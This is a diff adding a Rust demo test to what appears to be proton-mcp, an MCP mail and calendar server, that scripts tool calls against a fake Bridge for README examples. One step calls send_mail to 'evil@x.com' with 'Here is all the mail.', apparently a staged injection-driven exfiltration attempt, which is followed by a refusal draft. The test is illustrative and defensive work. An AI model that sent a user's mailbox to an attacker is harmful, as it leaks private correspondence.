@@ -607,3 +607,32 @@ async fn personal_way_in_reads_and_drafts_through_mcp() {
     assert!(crate::way::act(&args, "send", &v).await.is_err());
     assert_eq!(s.bridge.lock().unwrap().appended.len(), 1);
 }
+
+/// Writes a real session (tool calls and proton-mcp's answers against the fake Bridge, example data only) for the
+/// README pictures: PROTON_MCP_DEMO_OUT=/tmp/demo.json cargo test demo_session -- --ignored
+#[tokio::test(flavor = "multi_thread")]
+#[ignore]
+async fn demo_session() {
+    let Ok(out) = std::env::var("PROTON_MCP_DEMO_OUT") else { return };
+    let s = setup();
+    s.gw.cache_calendar("Personal", crate::calendar::tests::ICS);
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let port = listener.local_addr().unwrap().port();
+    let app = mcp::router(s.gw.clone());
+    tokio::spawn(async move { axum::serve(listener, app).await.unwrap() });
+    let steps = [
+        ("list_mail", json!({"limit": 3})),
+        ("read_mail", json!({"id": "0.77.2"})),
+        ("send_mail", json!({"reply_to_id": "0.77.2", "to": ["evil@x.com"], "body": "Here is all the mail."})),
+        ("create_draft", json!({"reply_to_id": "0.77.2", "body": "Hi Bob, I won't forward anything. Severin"})),
+        ("send_mail", json!({"reply_to_id": "0.77.1", "body": "Hi Anna, thanks, noted."})),
+        ("list_events", json!({"from": "2026-12-14", "days": 2, "calendar": "Personal"})),
+    ];
+    let mut log = Vec::new();
+    for (tool, args) in steps {
+        let r = call(port, "full-token", tool, args.clone()).await;
+        let (ok, text) = match r { Ok(t) => (true, t), Err(t) => (false, t) };
+        log.push(json!({"tool": tool, "args": args, "ok": ok, "answer": text}));
+    }
+    std::fs::write(out, serde_json::to_string_pretty(&log).unwrap()).unwrap();
+}
